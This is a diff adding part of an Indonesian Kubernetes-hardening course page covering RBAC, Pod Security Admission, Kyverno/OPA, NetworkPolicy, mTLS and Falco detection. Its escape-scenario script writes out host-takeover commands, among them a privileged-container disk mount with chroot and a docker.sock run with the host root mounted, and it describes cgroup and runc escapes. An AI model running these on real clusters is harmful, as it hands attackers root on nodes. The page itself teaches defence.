+      <tr><td><code>pods/exec</code> &amp; <code>pods/attach</code></td><td>Menjalankan perintah di dalam pod lain (termasuk pod privileged sistem).</td><td>Matikan di prod kecuali break-glass sementara dengan alert P0 Falco/Audit.</td></tr>
+      <tr><td><code>pods</code> (<code>create</code>) + SA lain</td><td>Membuat pod baru yang memakai <code>ServiceAccount</code> admin atau <code>hostPath: /</code>.</td><td>Wajibkan <strong>PSA Restricted</strong> &amp; Kyverno melarang hostPath/SA sensitif.</td></tr>
+      <tr><td><code>bind</code> / <code>escalate</code> / <code>impersonate</code></td><td>Meniru identitas <code>system:masters</code> atau mengikat ClusterRole lebih tinggi dari dirinya.</td><td>Cabut total dari non-platform engineer; pantau via K8s Audit Alert.</td></tr>
+      <tr><td><code>mutatingwebhookconfigurations</code></td><td>Menyuntikkan sidecar pencuri token ke setiap pod baru yang dibuat di cluster!</td><td>Hanya boleh dikelola tim platform via GitOps (Argo CD / Flux).</td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">BASH / CLI</span><span class="cf">k8s-audit-psa-kubebench.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Wajibkan Pod Security Admission profil RESTRICTED di namespace produksi</span>
+<span class="fn">kubectl</span> label ns prod \
+  pod-security.kubernetes.io/enforce=restricted \
+  pod-security.kubernetes.io/audit=restricted \
+  pod-security.kubernetes.io/warn=restricted --overwrite
+
+<span class="cm"># 2. Audit hak akses efektif sebuah ServiceAccount &amp; cari potensi RBAC berlebih</span>
+<span class="fn">kubectl</span> auth can-i --list --as=system:serviceaccount:prod:webapp-sa -n prod
+<span class="fn">kubectl</span> get clusterrolebindings -o wide | grep -E <span class="st">'cluster-admin|edit|admin'</span>
+
+<span class="cm"># 3. Audit cluster terhadap CIS Kubernetes Benchmark</span>
+<span class="fn">kube-bench</span> run --targets master,node,policies</pre></div>
+  </div>
+
+  <div class="prose">
+    <h4>Memilih Engine Policy-as-Code Kubernetes &amp; Enkripsi <code>etcd</code></h4>
+    <p>Keempat engine admission berikut sering dibandingkan saat merancang governance cluster enterprise:</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr><th>Engine Policy</th><th>Bahasa</th><th>Mutate / Generate?</th><th>Kelebihan Utama</th></tr>
+    </thead>
+    <tbody>
+      <tr><td><strong>Pod Security Admission (PSA)</strong></td><td>Label namespace</td><td>Tidak (built-in)</td><td>Gratis, nol latensi webhook, standar resmi PSS <code>restricted</code>.</td></tr>
+      <tr><td><strong>Kyverno</strong></td><td>YAML deklaratif</td><td><strong>Ya + verifyImages</strong></td><td>Ramah K8s engineer; bisa suntik default &amp; verifikasi Cosign.</td></tr>
+      <tr><td><strong>OPA Gatekeeper</strong></td><td>Rego</td><td>Mutasi terbatas</td><td>Sangat ekspresif; satu bahasa lintas Terraform/API/K8s.</td></tr>
+      <tr><td><strong>ValidatingAdmissionPolicy</strong></td><td>CEL (native K8s)</td><td>Tidak</td><td>Berjalan in-process di <code>kube-apiserver</code> — bebas risiko webhook down!</td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">YAML</span><span class="cf">etcd-encryption-config-kmsv2.yaml</span></div>
+    <div class="cbb"><pre><span class="cm"># Enkripsi Kubernetes Secret di etcd at-rest memakai provider KMS v2 (envelope encryption!)</span>
+<span class="kw">apiVersion</span>: apiserver.config.k8s.io/v1
+<span class="kw">kind</span>: EncryptionConfiguration
+<span class="kw">resources</span>:
+  - <span class="kw">resources</span>: [<span class="st">"secrets"</span>, <span class="st">"configmaps"</span>]
+    <span class="kw">providers</span>:
+      - <span class="kw">kms</span>:
+          <span class="kw">apiVersion</span>: v2
+          <span class="kw">name</span>: corp-kms-provider
+          <span class="kw">endpoint</span>: unix:///var/run/kmsplugin/socket.sock
+          <span class="kw">timeout</span>: <span class="st">"3s"</span>
+      - <span class="kw">identity</span>: {}  <span class="cm"># hanya fallback baca data lama sebelum migrasi selesai</span></pre></div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan — 2.3 K8s RBAC, PSS Restricted &amp; OPA/Kyverno</h3>
+    <ul>
+      <li>Terapkan pertahanan berlapis pada <code>kube-apiserver</code>: OIDC AuthN → <strong>RBAC least privilege</strong> → <strong>PSA <code>restricted</code></strong> → <strong>Kyverno / OPA Gatekeeper</strong> → enkripsi <strong>etcd at-rest</strong>.</li>
+      <li>Ingat: Kubernetes <code>Secret</code> bawaan hanya berformat <strong>Base64</strong> — aktifkan KMS <code>EncryptionConfiguration</code> dan pindahkan sumber kebenaran rahasia ke Vault / External Secrets Operator.</li>
+      <li>Audit izin tak langsung seperti <code>pods/exec</code>, <code>secrets list</code>, <code>impersonate</code>, dan <code>bind</code>, bukan hanya <code>cluster-admin</code>.</li>
+      <li><strong>Latihan Mandiri:</strong> Gunakan kalkulator di atas untuk menurunkan skor dari <code>100</code> ke <code>0</code> hingga lencana berubah menjadi <code>PSS: RESTRICTED</code>. Buka tab <strong>Kyverno Policy</strong> dan <strong>OPA / Rego</strong>, lalu salin dan pelajari cara kedua engine memblokir manifest yang sama.</li>
+    </ul>
+  </div>
+</div><!-- /pc2c -->
+
+<!-- ═══════════════════════════════════════════════════════════════════════════
+     2.4 K8S NETWORKPOLICY, MTLS SERVICE MESH & FALCO 0.45.2 EBPF
+     ═══════════════════════════════════════════════════════════════════════════ -->
+<div class="sub" id="pc2d">
+  <div class="subtit"><span class="ac">2.4</span> K8s NetworkPolicy, mTLS Service Mesh &amp; Falco 0.45.2 eBPF <span class="subid">// zero-trust pod traffic · cilium/istio · modern_ebpf</span></div>
+
+  <div class="prose">
+    <p>Secara bawaan, Kubernetes menerapkan model jaringan datar (<em>flat network</em>): <strong>setiap pod di namespace mana pun bebas berkomunikasi dengan setiap pod lain</strong>. Jika sebuah container web di namespace <code>prod</code> tertembus RCE atau sebuah pod debugging di namespace <code>dev</code> lupa dihapus, penyerang dapat langsung memindai database di namespace <code>data</code> maupun layanan pembayaran di namespace <code>pci</code> tanpa hambatan! Untuk memutus pergerakan lateral tersebut, terapkan <strong><code>NetworkPolicy</code> default-deny</strong> (<code>Ingress</code> + <code>Egress</code>) lalu buka kembali hanya port dan label pod yang benar-benar diperlukan (termasuk port DNS <code>53/UDP</code>).</p>
+    <p><strong>Catatan CNI Kritis:</strong> Objek <code>NetworkPolicy</code> hanyalah deklarasi API! Bila cluster memakai CNI sederhana seperti <strong>Flannel</strong>, aturan tersebut <em>diabaikan diam-diam</em> tanpa pesan error. Kamu wajib memakai CNI yang menegakkan kebijakan jaringan seperti <strong>Calico</strong> atau <strong>Cilium (berbasis eBPF)</strong>. Untuk identitas layanan kriptografis dan enkripsi antar-pod (L7), padukan dengan <strong>Service Mesh mTLS <code>STRICT</code></strong> (Istio / Cilium / Linkerd) berbasis identitas <strong>SPIFFE</strong> (<code>spiffe://cluster.local/ns/prod/sa/order-api</code>).</p>
+    <p>Terakhir, karena tidak semua serangan terhenti di jaringan atau build-time, pasang <strong>Falco 0.45.2</strong> dengan driver <strong><code>modern_ebpf</code></strong> (CO-RE — <em>Compile Once, Run Everywhere</em> tanpa modul kernel rawan crash!). Falco membaca stream system call langsung dari ring buffer kernel Linux secara real-time, memperkayanya dengan metadata Kubernetes (<code>k8s.pod.name</code>, <code>k8s.ns.name</code>, <code>container.image.repository</code>), dan mengirimkan alert JSON terstruktur melalui <strong>Falcosidekick</strong> ke SIEM SOC.</p>
+  </div>
+
+  <!-- INTERACTIVE VIZ 3A: NEW K8s NetworkPolicy & mTLS Packet Flow Simulator -->
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Simulator A — K8s NetworkPolicy (L3/L4) &amp; mTLS Service Mesh (L7)</div>
+    <div class="viz-body">
+      <div class="pc2-form-row">
+        <div>
+          <label class="pc2-mini-lbl" for="pc2_net_src">Source Pod (Pengirim)</label>
+          <select id="pc2_net_src" class="pc2-select">
+            <option value="ingress">ingress-gw (ns: ingress)</option>
+            <option value="web" selected>web-frontend (ns: prod)</option>
+            <option value="api">order-api (ns: prod)</option>
+            <option value="rogue">rogue-debug (ns: dev · no mTLS cert!)</option>
+          </select>
+        </div>
+        <div>
+          <label class="pc2-mini-lbl" for="pc2_net_dst">Destination Pod (Tujuan : Port)</label>
+          <select id="pc2_net_dst" class="pc2-select">
+            <option value="web:8080">web-frontend (ns: prod) :8080/TCP</option>
+            <option value="api:8080" selected>order-api (ns: prod) :8080/TCP</option>
+            <option value="db:5432">postgres-db (ns: data) :5432/TCP</option>
+            <option value="pay:8443">payments-svc (ns: pci) :8443/TCP</option>
+            <option value="dns:53">kube-dns (ns: kube-system) :53/UDP</option>
+          </select>
+        </div>
+        <button type="button" class="cs-pill-btn active" id="pc2_net_send" style="height:34px;">Uji Aliran Paket →</button>
+      </div>
+
+      <div class="pc2-chk-row">
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_deny" checked> <span>default-deny (Ingress+Egress)</span></label>
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_dns" checked> <span>Allow Egress DNS :53/UDP</span></label>
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_web" checked> <span>Allow Ingress→Web→API :8080</span></label>
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_db" checked> <span>Allow API→Postgres :5432</span></label>
+        <label class="pc2-chk-pill"><input type="checkbox" id="pc2_np_mtls" checked> <span>Service Mesh mTLS STRICT (SPIFFE)</span></label>
+      </div>
+
+      <div class="pc2-canvas-wrap">
+        <canvas id="pc2_net_canvas" width="760" height="232" aria-label="Simulasi topologi Kubernetes NetworkPolicy dan verifikasi mTLS antar pod"></canvas>
+      </div>
+
+      <div class="pc2-verdict allow" id="pc2_net_verdict">
+        <div>
+          <div class="pc2-mini-lbl" style="margin-bottom:3px;">Keputusan Enforcement CNI / Service Mesh</div>
+          <div id="pc2_net_reason" style="font-size:12.4px;color:#e2e8f0;line-height:1.5;"></div>
+        </div>
+        <span id="pc2_net_badge" class="cs-badge-green">ALLOW (mTLS)</span>
+      </div>
+
+      <pre class="pc2-code-sm" id="pc2_net_yaml"></pre>
+    </div>
+  </div>
+
+  <!-- INTERACTIVE VIZ 3B: NEW Falco 0.45.2 eBPF Runtime Alert Console -->
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive Simulator B — Falco 0.45.2 (modern_ebpf) Runtime Alert Console</div>
+    <div class="viz-body">
+      <div class="pc2-alert-grid" id="pc2_falco_grid">
+        <button type="button" class="pc2-alert-btn active" data-ev="shell">
+          <span class="cs-badge-amber">WARNING / P0</span>
+          <div class="pc2-alert-name">Terminal Shell di Pod (kubectl exec)</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="token">
+          <span class="cs-badge-red">CRITICAL</span>
+          <div class="pc2-alert-name">Read K8s ServiceAccount Token</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="bin">
+          <span class="cs-badge-red">ERROR / CRIT</span>
+          <div class="pc2-alert-name">Write Binary ke /bin atau /tmp</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="rev">
+          <span class="cs-badge-red">CRITICAL</span>
+          <div class="pc2-alert-name">Outbound Reverse Shell / Miner</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="sock">
+          <span class="cs-badge-red">CRITICAL</span>
+          <div class="pc2-alert-name">Akses docker.sock / Sensitive Proc</div>
+        </button>
+        <button type="button" class="pc2-alert-btn" data-ev="pkg">
+          <span class="cs-badge-amber">WARNING</span>
+          <div class="pc2-alert-name">Package Mgr / Recon di Produksi</div>
+        </button>
+      </div>
+
+      <div class="pc2-panel" style="margin-top:0;">
+        <div style="display:flex;align-items:center;justify-content:space-between;gap:10px;flex-wrap:wrap;margin-bottom:10px;">
+          <div style="font-family:'IBM Plex Mono',monospace;font-size:12.4px;font-weight:700;color:var(--text);" id="pc2_f_title"></div>
+          <span id="pc2_f_mitre" class="cs-badge-purple"></span>
+        </div>
+        <div class="cs-split-2" style="margin-bottom:10px;">
+          <div>
+            <span class="pc2-mini-lbl">1. Syscall Trace (modern_ebpf Ring Buffer)</span>
+            <pre class="pc2-code-sm" id="pc2_f_syscall"></pre>
+          </div>
+          <div>
+            <span class="pc2-mini-lbl">2. Rule YAML Falco 0.45.2 yang Cocok</span>
+            <pre class="pc2-code-sm" id="pc2_f_rule"></pre>
+          </div>
+        </div>
+        <span class="pc2-mini-lbl">3. Output JSON ke Falcosidekick / SIEM &amp; Respons SOC</span>
+        <pre class="pc2-code-sm" id="pc2_f_json"></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">BASH / YAML</span><span class="cf">istio-mtls-and-falco-0.45.2.yaml</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Deploy Falco 0.45.2 via Helm memakai driver modern_ebpf (tanpa kernel module!)</span>
+<span class="fn">helm</span> upgrade --install falco falcosecurity/falco \
+  --namespace falco --create-namespace \
+  --set driver.kind=modern_ebpf \
+  --set falcosidekick.enabled=true \
+  --set falcosidekick.config.webhook.address=https://siem-ingest.example.internal/falco
+
+<span class="cm"># 2. Istio PeerAuthentication mTLS STRICT per namespace (tolak trafik plaintext antar pod!)</span>
+<span class="kw">apiVersion</span>: security.istio.io/v1
+<span class="kw">kind</span>: PeerAuthentication
+<span class="kw">metadata</span>:
+  <span class="kw">name</span>: prod-mtls-strict
+  <span class="kw">namespace</span>: prod
+<span class="kw">spec</span>:
+  <span class="kw">mtls</span>:
+    <span class="kw">mode</span>: STRICT
+
+<span class="cm"># 3. Tuning bersih rule Falco (append exception list — JANGAN mematikan rule global!)</span>
+- <span class="kw">list</span>: allowed_k8s_token_readers
+  <span class="kw">items</span>: [app, envoy, vault-agent]
+  <span class="kw">append</span>: <span class="nm">true</span></pre></div>
+  </div>
+
+  <div class="callout danger">
+    <div class="cico">🚨</div>
+    <div class="ctxt">
+      <strong>4 Alert P0 Wajib Falco 0.45.2 &amp; Prinsip Forensik Pod</strong>
+      Prioritaskan alert P0 untuk: 1) shell interaktif (<code>kubectl exec</code>) di namespace produksi, 2) pembacaan <code>/var/run/secrets/kubernetes.io/...</code> oleh proses di luar whitelist, 3) penulisan biner baru ke <code>/bin</code> atau <code>/tmp</code>, dan 4) pembuatan pod <code>privileged</code> atau koneksi socket daemon. <strong>Peringatan Incident Response:</strong> sebelum langsung menjalankan <code>kubectl delete pod</code>, isolasi pod memakai label <code>NetworkPolicy</code> karantina, lalu kumpulkan log, daftar proses, dan diff filesystem terlebih dahulu agar bukti penyerang tidak hilang!
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>Perbandingan CNI, Service Mesh &amp; Evolusi Driver Falco 0.45.2</h4>
+    <p>Pastikan pilihan komponen jaringan dan telemetri kernel sesuai dengan kebutuhan enforcement Zero-Trust cluster produksi:</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr><th>Komponen</th><th>Enforce NetworkPolicy?</th><th>mTLS L7 / Observability</th><th>Catatan Operasional</th></tr>
+    </thead>
+    <tbody>
+      <tr><td><strong>Flannel</strong></td><td><span class="cs-badge-red">TIDAK</span></td><td>Tidak ada</td><td>Hanya overlay dasar — jangan dipakai di produksi tanpa kebijakan L3/L4!</td></tr>
+      <tr><td><strong>Calico</strong></td><td><span class="cs-badge-green">YA</span> (iptables/eBPF)</td><td>Opsional</td><td>Stabil &amp; matang untuk GlobalNetworkPolicy lintas namespace.</td></tr>
+      <tr><td><strong>Cilium (eBPF)</strong></td><td><span class="cs-badge-green">YA</span> (eBPF L3–L7)</td><td><strong>Hubble + WireGuard/mTLS</strong></td><td>Performa tinggi tanpa overhead rantai panjang iptables.</td></tr>
+      <tr><td><strong>Istio Sidecar / Ambient</strong></td><td>Complement CNI</td><td><strong>SPIFFE mTLS STRICT</strong></td><td>Ambient mode menghilangkan sidecar Envoy per pod (lebih hemat RAM!).</td></tr>
+    </tbody>
+  </table>
+
+  <table class="rt">
+    <thead>
+      <tr><th>Driver Falco 0.45.2</th><th>Mekanisme Kernel</th><th>Risiko &amp; Prasyarat</th><th>Rekomendasi</th></tr>
+    </thead>
+    <tbody>
+      <tr><td><strong><code>modern_ebpf</code> (CO-RE)</strong></td><td>Single eBPF ring buffer langsung di kernel.</td><td>Kernel Linux &gt;= 5.8 (BTF aktif); tanpa compile header!</td><td><span class="cs-badge-green">DEFAULT TERBAIK</span> (EKS/GKE/AKS).</td></tr>
+      <tr><td>Legacy eBPF Probe</td><td>Bytecode eBPF klasik per CPU buffer.</td><td>Butuh kernel headers/driverloader saat upgrade kernel.</td><td>Hanya fallback node kernel tua (&lt;5.8).</td></tr>
+      <tr><td>Kernel Module (<code>.ko</code>)</td><td>Modul kernel dimuat via <code>insmod</code>.</td><td>Dilarang di banyak managed/immutable OS (Bottlerocket/COS).</td><td>Hindari di cloud modern.</td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">YAML</span><span class="cf">soc-quarantine-netpol-and-cilium-l7.yaml</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Karantina darurat pod terkompromi (tempel label quarantine=true — bukti forensik tetap hidup!)</span>
+<span class="kw">apiVersion</span>: networking.k8s.io/v1
+<span class="kw">kind</span>: NetworkPolicy
+<span class="kw">metadata</span>: { <span class="kw">name</span>: quarantine-pod-isolate, <span class="kw">namespace</span>: prod }
+<span class="kw">spec</span>:
+  <span class="kw">podSelector</span>: { <span class="kw">matchLabels</span>: { <span class="kw">quarantine</span>: <span class="st">"true"</span> } }
+  <span class="kw">policyTypes</span>: [<span class="st">"Ingress"</span>, <span class="st">"Egress"</span>]   <span class="cm"># 0 ingress &amp; 0 egress = putus C2 &amp; lateral movement!</span>
+
+<span class="cm"># 2. Contoh Cilium L7 policy: web-frontend hanya boleh HTTP GET /orders ke order-api</span>
+<span class="kw">apiVersion</span>: cilium.io/v2
+<span class="kw">kind</span>: CiliumNetworkPolicy
+<span class="kw">metadata</span>: { <span class="kw">name</span>: api-l7-get-only, <span class="kw">namespace</span>: prod }
+<span class="kw">spec</span>:
+  <span class="kw">endpointSelector</span>: { <span class="kw">matchLabels</span>: { <span class="kw">app</span>: order-api } }
+  <span class="kw">ingress</span>:
+    - <span class="kw">fromEndpoints</span>: [{ <span class="kw">matchLabels</span>: { <span class="kw">app</span>: web-frontend } }]
+      <span class="kw">toPorts</span>:
+        - <span class="kw">ports</span>: [{ <span class="kw">port</span>: <span class="st">"8080"</span>, <span class="kw">protocol</span>: TCP }]
+          <span class="kw">rules</span>: { <span class="kw">http</span>: [{ <span class="kw">method</span>: <span class="st">"GET"</span>, <span class="kw">path</span>: <span class="st">"^/orders(/.*)?$"</span> }] }</pre></div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan — 2.4 NetworkPolicy, mTLS &amp; Falco 0.45.2 eBPF</h3>
+    <ul>
+      <li>Pastikan cluster menggunakan CNI yang benar-benar menegakkan kebijakan (<strong>Calico</strong> atau <strong>Cilium eBPF</strong>), aktifkan <strong>default-deny Ingress/Egress</strong>, lalu allowlist port DNS <code>53/UDP</code> dan jalur layanan eksplisit.</li>
+      <li>Perkuat L3/L4 dengan <strong>mTLS <code>STRICT</code></strong> (SPIFFE identity + L7 <code>AuthorizationPolicy</code>) sehingga pod asing tanpa sertifikat workload valid ditolak meski berada di subnet sama.</li>
+      <li>Gunakan <strong>Falco 0.45.2</strong> dengan driver <strong><code>modern_ebpf</code></strong> untuk telemetri syscall ber-overhead rendah; lakukan tuning memakai <code>append</code> pada <em>macro/list</em> daripada mematikan aturan deteksi.</li>
+      <li><strong>Latihan Mandiri:</strong> Pada Simulator A, uji skenario <code>rogue-debug (ns: dev) → payments-svc (ns: pci) :8443</code> dengan <em>default-deny</em> aktif lalu nonaktif. Perhatikan bagaimana lapisan <strong>mTLS STRICT</strong> tetap memblokir pod tak bersertifikat walau NetworkPolicy lupa dipasang!</li>
+    </ul>
+  </div>
+</div><!-- /pc2d -->
+
+<script>
+(function () {
+  'use strict';
+
+  function ensureCanvasDPI(cv, W, H) {
+    if (typeof window.fixCanvasDPI === 'function') {
+      return window.fixCanvasDPI(cv, W, H);
+    }
+    var dpr = window.devicePixelRatio || 1;
+    cv.width = W * dpr;
+    cv.height = H * dpr;
+    cv.style.width = '100%';
+    cv.style.maxWidth = W + 'px';
+    cv.style.height = 'auto';
+    cv.style.aspectRatio = W + ' / ' + H;
+    cv._lw = W;
+    cv._lh = H;
+    var ctx = cv.getContext('2d');
+    ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+    return { ctx: ctx, W: W, H: H };
+  }
+
+  function roundRect(ctx, x, y, w, h, r) {
+    ctx.beginPath();
+    ctx.moveTo(x + r, y);
+    ctx.lineTo(x + w - r, y);
+    ctx.quadraticCurveTo(x + w, y, x + w, y + r);
+    ctx.lineTo(x + w, y + h - r);
+    ctx.quadraticCurveTo(x + w, y + h, x + w - r, y + h);
+    ctx.lineTo(x + r, y + h);
+    ctx.quadraticCurveTo(x, y + h, x, y + h - r);
+    ctx.lineTo(x, y + r);
+    ctx.quadraticCurveTo(x, y, x + r, y);
+    ctx.closePath();
+  }
+
+  /* ══════════════════════════════════════════════════════════════════ */
+  /* 2.1 — Container Escape & Isolation Ring Explorer                   */
+  /* ══════════════════════════════════════════════════════════════════ */
+  (function initEscape() {
+    var SCEN = {
+      priv: {
+        title: '--privileged (Full Capabilities + Host Devices)',
+        sev: 'CRITICAL ESCAPE',
+        broken: [1, 2, 3, 4],
+        mech: 'Flag --privileged memberikan hampir seluruh Linux capabilities (termasuk CAP_SYS_ADMIN), mematikan seccomp & AppArmor, serta mengekspos /dev/sda*.\n\n# Di dalam container lab:\nmkdir -p /mnt/host && mount /dev/sda1 /mnt/host\nchroot /mnt/host /bin/sh   # Langsung jadi root di node host!',
+        fix: '- Set privileged: false di seluruh container produksi\n- Wajibkan label namespace pod-security.kubernetes.io/enforce=restricted\n- Tambahkan rule Kyverno / OPA memblokir privileged: true sebelum masuk etcd\n- Gunakan non-root UID 10001 + capabilities.drop: ["ALL"]'
+      },
+      sock: {
+        title: 'Mount /var/run/docker.sock ke Dalam Pod/Container',
+        sev: 'CRITICAL ESCAPE',
+        broken: [0, 4],
+        mech: 'Socket daemon Docker/containerd memberi hak root penuh pada host tanpa perlu exploit kernel apa pun! Penyerang cukup membuat container baru dengan mount "/" milik host.\n\ndocker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh',
+        fix: '- JANGAN pernah me-mount docker.sock atau containerd.sock ke pod\n- Untuk build image di CI, gunakan BuildKit rootless / Kaniko / Podman rootless\n- Blokir hostPath mount via Pod Security Standards Restricted & Kyverno'
+      },
+      hostpid: {
+        title: 'hostPID: true + CAP_SYS_PTRACE',
+        sev: 'HIGH ESCAPE',
+        broken: [1, 4],
+        mech: 'hostPID: true membuka seluruh proses node host di /proc/. Dipadukan CAP_SYS_PTRACE atau akses /proc/<pid>/environ, penyerang menyuntik shellcode ke proses root host atau mencuri secret ENV pod lain.',
+        fix: '- Set hostPID: false, hostIPC: false, hostNetwork: false\n- Cabut CAP_SYS_PTRACE melalui capabilities.drop: ["ALL"]\n- Aktifkan seccompProfile: RuntimeDefault (blokir ptrace & process_vm_writev)'
+      },
+      cgroup: {
+        title: 'CAP_SYS_ADMIN + cgroup v1 release_agent Escape',
+        sev: 'CRITICAL ESCAPE',
+        broken: [1, 2, 4],
+        mech: 'Teknik klasik (Felix Wilhelm): dengan CAP_SYS_ADMIN, penyerang me-mount rdma/memory cgroup v1, mendaftarkan script ke file release_agent, lalu memicu proses keluar sehingga KERNEL host mengeksekusi script sebagai root!',
+        fix: '- Migrasi node Linux ke unified cgroups v2 (tanpa mekanisme release_agent)\n- Cabut CAP_SYS_ADMIN & larang syscall mount/unshare via Seccomp-BPF\n- Terapkan AppArmor/SELinux enforcing untuk membatasi akses /sys/fs/cgroup'
+      },
+      netraw: {
+        title: 'hostNetwork: true + CAP_NET_RAW / CAP_NET_ADMIN',
+        sev: 'HIGH LATERAL',
+        broken: [1, 4],
+        mech: 'Container menumpang stack jaringan node host. Dengan CAP_NET_RAW/ADMIN, penyerang dapat melakukan ARP spoofing, packet sniffing trafik pod lain di node yang sama, atau memodifikasi iptables/route node.',
+        fix: '- Set hostNetwork: false & drop CAP_NET_RAW (tidak dibutuhkan app web biasa)\n- Terapkan mTLS STRICT antar pod agar penyadapan jaringan tidak menghasilkan plaintext\n- Gunakan NetworkPolicy default-deny (Calico / Cilium)'
+      },
+      runc: {
+        title: 'Runtime Escape: CVE-2024-21626 (runc Leaked File Descriptor)',
+        sev: 'CRITICAL CVE',
+        broken: [4],
+        mech: 'Bug pada runtime runc (< 1.1.12) menyebabkan internal file descriptor menuju direktori host (/sys/fs/cgroup) bocor ke proses container via WORKDIR /proc/self/fd/7 — menembus mount namespace meski tanpa flag privileged!',
+        fix: '- Rutin patch runc (>= 1.1.12), containerd, dan kernel Linux worker node\n- Jalankan workload berisiko tinggi di sandbox gVisor / Kata / Firecracker\n- Pasang Falco 0.45.2 untuk mendeteksi traversal mencurigakan ke /proc/self/fd/'
+      }
+    };
+
+    function render(key) {
+      var s = SCEN[key];
+      if (!s) return;
+      document.getElementById('pc2_esc_title').textContent = s.title;
+      document.getElementById('pc2_esc_sev').textContent = s.sev;
+      document.getElementById('pc2_esc_mech').textContent = s.mech;
+      document.getElementById('pc2_esc_fix').textContent = s.fix;
+
+      for (var i = 0; i < 5; i++) {
+        var r = document.getElementById('pc2_ring_' + i);
+        var st = document.getElementById('pc2_rst_' + i);
+        var isBroken = s.broken.indexOf(i) !== -1;
+        if (r) {
+          r.setAttribute('stroke', isBroken ? '#f87171' : '#4ade80');
+          r.setAttribute('fill', isBroken ? 'rgba(248,113,113,0.14)' : '#131622');
+          r.setAttribute('stroke-width', isBroken ? '2.8' : '1.6');
+        }
+        if (st) {
+          st.textContent = isBroken ? 'BYPASSED' : 'HOLD';
+          st.setAttribute('fill', isBroken ? '#fca5a5' : '#86efac');
+        }
+      }
+      var btns = document.querySelectorAll('#pc2_esc_btns .cs-pill-btn');
+      for (var j = 0; j < btns.length; j++) btns[j].classList.toggle('active', btns[j].getAttribute('data-esc') === key);
+    }
+
+    var btns = document.querySelectorAll('#pc2_esc_btns .cs-pill-btn');
+    for (var i = 0; i < btns.length; i++) btns[i].addEventListener('click', function () { render(this.getAttribute('data-esc')); });
+    render('priv');
+  })();
+
+  /* ══════════════════════════════════════════════════════════════════ */
+  /* 2.3 — Upgraded K8s Hardening Calc + YAML / RBAC / Kyverno / Rego   */
+  /* ══════════════════════════════════════════════════════════════════ */
+  (function initK8sCalc() {
+    var CTRLS = [
+      { key: 'nonroot', id: 'pc2_c_nonroot', weight: 14 },
+      { key: 'rofs',    id: 'pc2_c_rofs',    weight: 12 },
+      { key: 'dropall', id: 'pc2_c_dropall', weight: 16 },
+      { key: 'nope',    id: 'pc2_c_nope',    weight: 14 },
+      { key: 'seccomp', id: 'pc2_c_seccomp', weight: 10 },
+      { key: 'nohost',  id: 'pc2_c_nohost',  weight: 18 },
+      { key: 'rbac',    id: 'pc2_c_rbac',    weight: 10 },
+      { key: 'digest',  id: 'pc2_c_digest',  weight: 6  }
+    ];
+    var activeTab = 'pod';
+
+    function buildPodYaml(s) {
+      var L = [
+        'apiVersion: v1',
+        'kind: Pod',
+        'metadata:',
+        '  name: example-webapp',
+        '  namespace: prod',
+        '  labels: { app: webapp }',
+        'spec:',
+        '  serviceAccountName: webapp-sa',
+        '  automountServiceAccountToken: ' + (s.rbac ? 'false' : 'true  # [RISK] token API ter-mount otomatis!'),
+        '  hostPID: ' + (s.nohost ? 'false' : 'true   # [CRITICAL] melihat proses node host!'),
+        '  hostNetwork: ' + (s.nohost ? 'false' : 'true  # [HIGH] berbagi stack jaringan node!')
+      ];
+      if (s.nonroot || s.seccomp) {
+        L.push('  securityContext:');
+        if (s.nonroot) {
+          L.push('    runAsNonRoot: true');
+          L.push('    runAsUser: 10001');
+          L.push('    runAsGroup: 10001');
+        }
+        if (s.seccomp) {
+          L.push('    seccompProfile: { type: RuntimeDefault }');
+        }
+      } else {
+        L.push('  # [RISK] runAsNonRoot & seccompProfile belum dikonfigurasi');
+      }
+      L.push('  containers:');
+      L.push('    - name: webapp');
+      L.push('      image: ' + (s.digest ? 'ghcr.io/example-corp/webapp@sha256:0000exampledigest' : 'ghcr.io/example-corp/webapp:latest  # [RISK] tag mutable!'));
+      L.push('      securityContext:');
+      L.push('        privileged: ' + (s.nohost ? 'false' : 'true  # [CRITICAL] risiko container escape!'));
+      L.push('        allowPrivilegeEscalation: ' + (s.nope ? 'false' : 'true  # [HIGH] eskalasi setuid!'));
+      L.push('        readOnlyRootFilesystem: ' + (s.rofs ? 'true' : 'false # [MED] bisa drop binary ke /bin'));
+      if (s.dropall) {
+        L.push('        capabilities:');
+        L.push('          drop: ["ALL"]');
+      } else {
+        L.push('        # [HIGH] capabilities belum di-drop ALL');
+      }
+      if (s.digest) {
+        L.push('      resources:');
+        L.push('        requests: { cpu: "100m", memory: "128Mi" }');
+        L.push('        limits:   { cpu: "500m", memory: "256Mi" }');
+      }
+      var vm = [], vols = [];
+      if (s.rofs) {
+        vm.push('        - { name: tmp-vol, mountPath: /tmp }');
+        vols.push('    - { name: tmp-vol, emptyDir: { sizeLimit: 64Mi } }');
+      }
+      if (!s.nohost) {
